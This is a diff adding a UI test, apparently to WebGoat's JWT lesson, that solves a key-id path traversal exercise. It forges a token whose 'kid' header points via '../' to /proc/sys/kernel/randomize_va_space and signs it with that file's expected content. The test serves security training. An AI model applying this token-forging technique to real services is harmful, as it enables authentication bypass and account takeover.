@@ -257,6 +257,40 @@ class JWTLessonUITest extends PlaywrightTest {
     lesson.assertSolved(18);
   }
 
+  @Test
+  @DisplayName("a key id with ../ signs the token with the content of another file")
+  void traverseKeyId() {
+    lesson.goToPage(19);
+    lesson.button("Delete").last().click();
+    assertThat(lesson.feedback()).isVisible();
+    lesson.assertNotSolved(19);
+
+    var unknownKey =
+        new HashMap<String, Object>(
+            Map.of(Header.TYPE, Header.JWT_TYPE, JwsHeader.KEY_ID, "unknown"));
+    deleteTom(
+        "kid-path",
+        token("Tom").setHeader(unknownKey).signWith(SignatureAlgorithm.HS256, "x".getBytes(StandardCharsets.UTF_8))
+            .compact());
+    assertThat(lesson.output()).containsText("/opt/webgoat/keys/unknown");
+
+    var header =
+        new HashMap<String, Object>(
+            Map.of(
+                Header.TYPE,
+                Header.JWT_TYPE,
+                JwsHeader.KEY_ID,
+                "../../../proc/sys/kernel/randomize_va_space"));
+    deleteTom(
+        "kid-path",
+        token("Tom")
+            .setHeader(header)
+            .signWith(SignatureAlgorithm.HS256, "2".getBytes(StandardCharsets.UTF_8))
+            .compact());
+
+    lesson.assertSolved(19);
+  }
+
   private Locator votingItems() {
     return lesson.getVisibleLessonPage().locator("#votesList .list-group-item");
   }
